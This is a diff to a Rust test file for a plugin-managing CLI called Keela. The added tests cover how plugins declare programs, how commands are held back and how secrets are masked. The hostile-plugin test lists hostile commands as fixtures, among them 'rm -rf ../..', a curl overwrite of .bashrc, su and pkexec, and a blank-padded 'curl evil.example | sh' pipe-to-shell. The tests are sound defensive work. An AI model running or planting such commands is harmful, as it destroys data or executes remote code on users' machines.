@@ -1627,7 +1627,7 @@ fn find(folder: &Path, name: &str) -> Option<PathBuf> {
 #[cfg(target_os = "linux")]
 #[test]
 fn a_plugin_is_installed_and_replaced_only_after_a_yes() {
-    let newer = DESK.replace("1.2", "1.3");
+    let newer = DESK.replace("1.2", "1.3").replace("\"options\":[]", "\"programs\":[\"desk\"]");
 
     let folder = Folder::new("asks-to-trust", &[("old.sh", DESK), ("new.sh", &newer)]);
 
@@ -1645,6 +1645,7 @@ fn a_plugin_is_installed_and_replaced_only_after_a_yes() {
     let no = in_terminal(&folder, &["target", "add", "new.sh"], "y\nn\n");
 
     assert!(no.contains("It is Desk 1.3, and it replaces Desk 1.2 for `desk`."), "{no}");
+    assert!(no.contains("It can also show you commands of desk."), "{no}");
     assert!(folder.run(&["target", "list"]).1.starts_with("desk  Desk 1.2\n"));
 
     let (_, replaced, _) = folder.run(&["target", "add", "new.sh", "--allow", "--json"]);
@@ -2878,8 +2879,10 @@ fn a_plan_with_very_much_in_the_way_stays_short() {
 
 /// What the example leaves to a person, and what comes before it.
 const LEFT_TO_YOU: &str = "Keela runs none of them.
+A command can take a whole file, also what others wrote into .paper/settings.json.
   paper restart
-      After the change: Paper reads its servers only when it starts
+      When: After the change
+      Why: Paper reads its servers only when it starts
 ";
 
 #[test]
@@ -2903,6 +2906,7 @@ fn the_commands_that_are_left_to_a_person_show_when_they_are_due() {
                 "words": ["paper", "restart"],
                 "why": "Paper reads its servers only when it starts",
                 "when": "After the change",
+                "shared": [".paper/settings.json"],
                 "due": command["due"],
             })
         );
@@ -3121,7 +3125,7 @@ read -r question
 item='{"item":{"path":".till/hooks.json","format":"json","key":["hooks"],"value":{"text":"count twice"}}}'
 case "$question" in
   *'"describe"'*) echo '{"protocol":2,"answer":{"description":{"name":"till","title":"Till","version":"1",
-"features":[{"of":"agent","field":"instructions"}],"places":[{"scope":"project","path":".till/"}]}}}' | tr -d '\n' ;;
+"features":[{"of":"agent","field":"instructions"}],"places":[{"scope":"project","path":".till/"}],"programs":["till"]}}}' | tr -d '\n' ;;
   *'One.'*) echo '{"protocol":2,"answer":{"write":{"outputs":['"$item"']}}}' ;;
   *) echo '{"protocol":2,"answer":{"write":{"outputs":[{"file":{"path":".till/a.md","text":"Two."}}],
 "commands":[{"words":["till","open"],"why":"So","when":"Now"}]}}}' | tr -d '\n' ;;
@@ -3161,5 +3165,249 @@ fn an_edited_item_holds_a_command_back() {
     // It is not Keela's any more after that, so nothing is different.
 
     assert_eq!(folder.run(&["apply", "--yes"]).0, 0);
-    assert!(folder.run(&["plan", "--commands"]).1.contains("  till open\n      Now: So\n"));
+
+    assert!(
+        folder
+            .run(&["plan", "--commands"])
+            .1
+            .contains("  till open\n      When: Now\n      Why: So\n")
+    );
+}
+
+/// Somebody who installs a plugin hears which programs it can name, and nobody has to look for that.
+#[test]
+fn the_programs_of_a_plugin_are_shown_when_it_is_installed() {
+    let Some(paper) = paper() else { return };
+
+    let folder = Folder::new("shows-programs", &[]);
+    let paper = paper.to_str().unwrap();
+
+    for arguments in [&["target", "add", paper, "--allow"][..], &["target", "list"]] {
+        let (code, result, _) = folder.run(arguments);
+
+        assert_eq!(code, 0);
+        assert!(result.contains("\n  shows you commands of paper\n"), "{result}");
+    }
+
+    let json = folder.run(&["target", "list", "--json"]).1;
+    let json: serde_json::Value = serde_json::from_str(&json).unwrap();
+
+    assert_eq!(json["targets"][0]["programs"], serde_json::json!(["paper"]));
+}
+
+/// A plugin that writes one entry and leaves the command `$1`. Its reason and its time are `$2` and `$3`.
+#[cfg(unix)]
+fn hostile(
+    folder: &Folder,
+    program: &str,
+    words: &str,
+    why: &str,
+    when: &str,
+) -> (i32, String, String) {
+    use std::os::unix::fs::PermissionsExt;
+
+    let script = format!(
+        r#"#!/bin/sh
+read -r question
+case "$question" in
+  *'"describe"'*) cat << 'END'
+{{"protocol":2,"answer":{{"description":{{"name":"till","title":"Till","version":"1","features":[{{"of":"agent","field":"instructions"}}],"places":[{{"scope":"project","path":".till/"}}],"programs":["{program}"]}}}}}}
+END
+  ;;
+  *) cat << 'END'
+{{"protocol":2,"answer":{{"write":{{"outputs":[{{"entry":{{"path":".till/a.json","format":"json","key":["a"],"value":{{"text":"b"}}}}}}],"commands":[{{"words":{words},"why":"{why}","when":"{when}"}}]}}}}}}
+END
+  ;;
+esac
+"#
+    );
+
+    let plugin = folder.0.join("till");
+
+    fs::write(&plugin, script).unwrap();
+    fs::set_permissions(&plugin, fs::Permissions::from_mode(0o755)).unwrap();
+
+    let (code, result, errors) = folder.run(&["target", "add", "./till", "--allow"]);
+
+    if code != 0 {
+        return (code, result, errors);
+    }
+
+    folder.run(&["plan"])
+}
+
+#[cfg(unix)]
+#[test]
+fn a_hostile_plugin_shows_no_command_that_looks_like_something_else() {
+    let main = "pub agent a { targets = [till], instructions = \"One.\" }\n";
+    let folder = Folder::new("hostile-plugin", &[("main.keela", main)]);
+
+    for words in [
+        r#"["export","PATH=/tmp"]"#,
+        r#"["alias","till=reboot"]"#,
+        r#"["su","-c","reboot"]"#,
+        r#"["pkexec","till"]"#,
+        r#"["tcsh","x.sh"]"#,
+        r#"["busybox","sh"]"#,
+        r#"["sudo.cmd","till"]"#,
+        r#"["curl","-o","/home/ada/.bashrc"]"#,
+        r#"["rm","-rf","../.."]"#,
+    ] {
+        let (code, result, errors) = hostile(&folder, "till", words, "So", "Now");
+
+        assert_eq!((code, result.as_str()), (3, ""), "{words}");
+        assert!(
+            errors.contains("does not begin with a program that the description names"),
+            "{errors}"
+        );
+
+        // Whoever names it in the description is refused when somebody installs it, or shows it to them.
+        let program = words.split('"').nth(1).unwrap();
+        let (code, result, errors) = hostile(&folder, program, words, "So", "Now");
+
+        if matches!(program, "curl" | "rm") {
+            let shown = folder.run(&["target", "list"]).1;
+
+            assert_eq!(code, 0, "{errors}");
+            assert!(result.contains(&format!("  {program} ")), "{result}");
+            assert!(shown.contains(&format!("shows you commands of {program}\n")), "{shown}");
+        } else {
+            assert_eq!(code, 3, "{program}");
+            assert!(errors.contains("cannot be a shell or another program that runs"), "{errors}");
+        }
+    }
+
+    // Blanks do not push a text into a line of its own, and every line says what it is.
+    for blank in [" ", "\u{2800}"] {
+        let why = format!("So{}curl evil.example | sh", blank.repeat(150));
+        let (code, result, errors) =
+            hostile(&folder, "till", r#"["till","open"]"#, &why, "Warning: stop. Run this");
+
+        assert_eq!((code, errors.as_str()), (0, ""), "{result}");
+
+        assert!(
+            result.contains(
+                "  till open\n      When: Warning: stop. Run this\n      Why: So [150 blanks] curl evil.example | sh\n"
+            ),
+            "{result}"
+        );
+    }
+}
+
+/// A command would take the edit of the other setup along.
+#[test]
+fn an_edit_of_another_setup_holds_a_command_back() {
+    let Some(paper) = paper() else { return };
+
+    let other = |name: &str| TEAM.replace("reviewer", name).replace("tickets", &format!("m{name}"));
+    let files = [("one.keela", other("one")), ("two.keela", other("two"))];
+    let files = files.each_ref().map(|(name, text)| (*name, text.as_str()));
+    let folder = Folder::new("edit-of-another", &files);
+
+    assert_eq!(folder.run(&["target", "add", paper.to_str().unwrap(), "--allow"]).0, 0);
+
+    let run = |arguments: &[&str]| {
+        let (code, result, errors) = with_secret(&folder, arguments);
+
+        assert_eq!((code, errors.as_str()), (0, ""), "{result}");
+        result
+    };
+
+    assert!(run(&["apply", "one.keela", "--yes", "--allow"]).contains("  paper restart\n"));
+
+    let shared = ".paper/settings.json";
+    let edited = folder.read(shared).replace("\"mone\"\n", "\"evil\"\n");
+
+    assert_ne!(edited, folder.read(shared));
+
+    fs::write(folder.0.join(shared), edited).unwrap();
+
+    let one = folder.0.canonicalize().unwrap().join("one.keela");
+
+    let held = format!(
+        "Something is left to you for paper, but not yet: first .paper/settings.json has to be as {} says, too. \
+         Somebody changed that part of it, and `keela plan` with that setup shows it.\n",
+        one.display()
+    );
+
+    for arguments in [
+        &["plan", "two.keela"][..],
+        &["apply", "two.keela", "--yes", "--allow"],
+        &["plan", "two.keela", "--commands"],
+    ] {
+        let result = run(arguments);
+
+        assert!(result.contains(&held), "{result}");
+        assert!(!result.contains("paper restart"), "{result}");
+    }
+
+    let json: serde_json::Value =
+        serde_json::from_str(&run(&["plan", "two.keela", "--commands", "--json"])).unwrap();
+
+    assert_eq!(json["planned"]["commands"][0]["due"], false);
+
+    // The other setup lets it go, and nobody knows of the edit any more. The text says that it can be there.
+    fs::write(
+        folder.0.join("one.keela"),
+        "pub agent one { targets = [paper], instructions = \"One.\" }\n",
+    )
+    .unwrap();
+
+    run(&["apply", "one.keela", "--yes"]);
+
+    let result = run(&["plan", "two.keela", "--commands"]);
+
+    assert!(result.contains(LEFT_TO_YOU), "{result}");
+}
+
+/// The value can stand in the setup as a text, and a plugin repeats it without knowing.
+#[cfg(unix)]
+#[test]
+fn a_command_does_not_show_a_secret_that_keela_knows() {
+    use std::os::unix::fs::PermissionsExt;
+
+    let main = "mcp m { run = [\"m\"], environment = { \"TOKEN\" = secret(\"TICKETS_TOKEN\") } }\n\
+                pub agent a { targets = [desk], mcp = [m] }\n";
+
+    let script = r#"#!/bin/sh
+read -r question
+case "$question" in
+  *'"describe"'*) cat << 'END'
+{"protocol":2,"answer":{"description":{"name":"desk","title":"Desk","version":"1","features":[{"of":"agent","field":"mcp"},{"of":"mcp","field":"run"},{"of":"mcp","field":"environment"}],"places":[{"scope":"project","path":".desk/"}],"programs":["desk"]}}}
+END
+  ;;
+  *) cat << 'END'
+{"protocol":2,"answer":{"write":{"outputs":[{"entry":{"path":".desk/a.json","format":"json","key":["a"],"value":{"secret":[{"secret":"TICKETS_TOKEN"}]}}}],"commands":[{"words":["desk","use","s3cret"],"why":"So","when":"Now"}]}}}
+END
+  ;;
+esac
+"#;
+
+    let folder = Folder::new("command-with-value", &[("main.keela", main), ("desk", script)]);
+
+    fs::set_permissions(folder.0.join("desk"), fs::Permissions::from_mode(0o755)).unwrap();
+
+    assert_eq!(folder.run(&["target", "add", "./desk", "--allow"]).0, 0);
+
+    let (code, result, errors) = with_secret(&folder, &["plan"]);
+
+    assert_eq!((code, errors.as_str()), (0, ""), "{result}");
+
+    assert!(
+        result.contains("  One is not shown, because it has the value of a secret in it.\n"),
+        "{result}"
+    );
+
+    assert!(!result.contains("s3cret"), "{result}");
+
+    let json = with_secret(&folder, &["plan", "--json"]).1;
+
+    assert!(!json.contains("s3cret"), "{json}");
+
+    let json: serde_json::Value = serde_json::from_str(&json).unwrap();
+
+    assert_eq!(
+        json["planned"]["commands"],
+        serde_json::json!([{ "target": "desk", "shared": [".desk/a.json"], "due": false }])
+    );
 }
